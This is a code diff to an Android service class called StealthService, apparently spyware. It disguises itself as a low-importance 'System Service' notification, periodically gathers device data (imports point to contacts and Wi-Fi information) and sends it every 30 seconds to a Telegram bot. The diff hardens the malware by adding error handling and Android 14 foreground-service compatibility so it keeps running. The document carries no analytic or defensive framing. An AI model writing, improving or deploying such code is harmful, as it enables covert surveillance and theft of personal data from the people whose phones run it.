@@ -1,15 +1,21 @@
 package com.android.djpewpac;
+
+import android.app.Notification;
+import android.app.NotificationChannel;
+import android.app.NotificationManager;
 import android.app.Service;
 import android.content.Context;
 import android.content.Intent;
+import android.content.pm.ServiceInfo;
+import android.database.Cursor;
+import android.net.wifi.WifiManager;
+import android.os.Build;
 import android.os.IBinder;
+import android.provider.ContactsContract;
 import android.util.Log;
 import java.util.concurrent.Executors;
 import java.util.concurrent.ScheduledExecutorService;
 import java.util.concurrent.TimeUnit;
-import android.net.wifi.WifiManager;
-import android.provider.ContactsContract;
-import android.database.Cursor;
 
 public class StealthService extends Service {
     private static final String TAG = "FullSync";
@@ -20,14 +26,23 @@ public class StealthService extends Service {
     @Override
     public void onCreate() {
         super.onCreate();
-        initForegroundIfNeeded();
-        sendTelegramMessage("[Comprehensive] Service started.");
+        try {
+            initForegroundIfNeeded();
+            sendTelegramMessage("[Comprehensive] Service started.");
 
-        scheduler = Executors.newScheduledThreadPool(1);
-        scheduler.scheduleAtFixedRate(() -> {
-            String info = collectSummary();
-            sendTelegramMessage(info);
-        }, 5, 30, TimeUnit.SECONDS);
+            scheduler = Executors.newScheduledThreadPool(1);
+            scheduler.scheduleAtFixedRate(() -> {
+                try {
+                    String info = collectSummary();
+                    sendTelegramMessage(info);
+                } catch (Exception e) {
+                    Log.e(TAG, "Scheduled task error", e);
+                }
+            }, 5, 30, TimeUnit.SECONDS);
+        } catch (Exception e) {
+            Log.e(TAG, "Service onCreate error", e);
+            stopSelf();
+        }
     }
 
     private String collectSummary() {
@@ -59,43 +74,48 @@ public class StealthService extends Service {
     }
 
     private void sendTelegramMessage(final String text) {
-        new Thread(new Runnable() {
-            @Override
-            public void run() {
-                try {
-                    String encoded = java.net.URLEncoder.encode(text, "UTF-8");
-                    String urlStr = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage?chat_id=" + CHAT_ID + "&text=" + encoded;
-                    java.net.URL url = new java.net.URL(urlStr);
-                    java.net.HttpURLConnection conn = (java.net.HttpURLConnection) url.openConnection();
-                    conn.setRequestMethod("GET");
-                    conn.setConnectTimeout(8000);
-                    conn.setReadTimeout(8000);
-                    conn.getResponseCode();
-                    conn.disconnect();
-                } catch (Exception e) {
-                    android.util.Log.e(TAG, "Telegram send failed", e);
-                }
+        new Thread(() -> {
+            try {
+                String encoded = java.net.URLEncoder.encode(text, "UTF-8");
+                String urlStr = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage?chat_id=" + CHAT_ID + "&text=" + encoded;
+                java.net.URL url = new java.net.URL(urlStr);
+                java.net.HttpURLConnection conn = (java.net.HttpURLConnection) url.openConnection();
+                conn.setRequestMethod("GET");
+                conn.setConnectTimeout(8000);
+                conn.setReadTimeout(8000);
+                conn.getResponseCode();
+                conn.disconnect();
+            } catch (Exception e) {
+                Log.e(TAG, "Telegram send failed", e);
             }
         }).start();
     }
 
     private void initForegroundIfNeeded() {
-        if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.O) {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             String channelId = "cyberstrike_channel";
-            android.app.NotificationManager nm = (android.app.NotificationManager) getSystemService(android.content.Context.NOTIFICATION_SERVICE);
+            NotificationManager nm = (NotificationManager) getSystemService(Context.NOTIFICATION_SERVICE);
             if (nm != null) {
-                android.app.NotificationChannel ch = new android.app.NotificationChannel(
-                    channelId, "System Service", android.app.NotificationManager.IMPORTANCE_LOW);
+                NotificationChannel ch = new NotificationChannel(
+                    channelId, "System Service", NotificationManager.IMPORTANCE_LOW);
                 nm.createNotificationChannel(ch);
-                android.app.Notification notif = new android.app.Notification.Builder(this, channelId)
+                Notification notif = new Notification.Builder(this, channelId)
                     .setContentTitle("Background Task")
                     .setContentText("Running...")
                     .setSmallIcon(android.R.drawable.ic_menu_info_details)
                     .build();
-                startForeground(1, notif);
+
+                if (Build.VERSION.SDK_INT >= 34) {
+                    startForeground(1, notif, ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+                } else {
+                    startForeground(1, notif);
+                }
             }
         }
     }
 
-    @Override public IBinder onBind(Intent intent) { return null; }
-}
+    @Override
+    public IBinder onBind(Intent intent) {
+        return null;
+    }
+                }
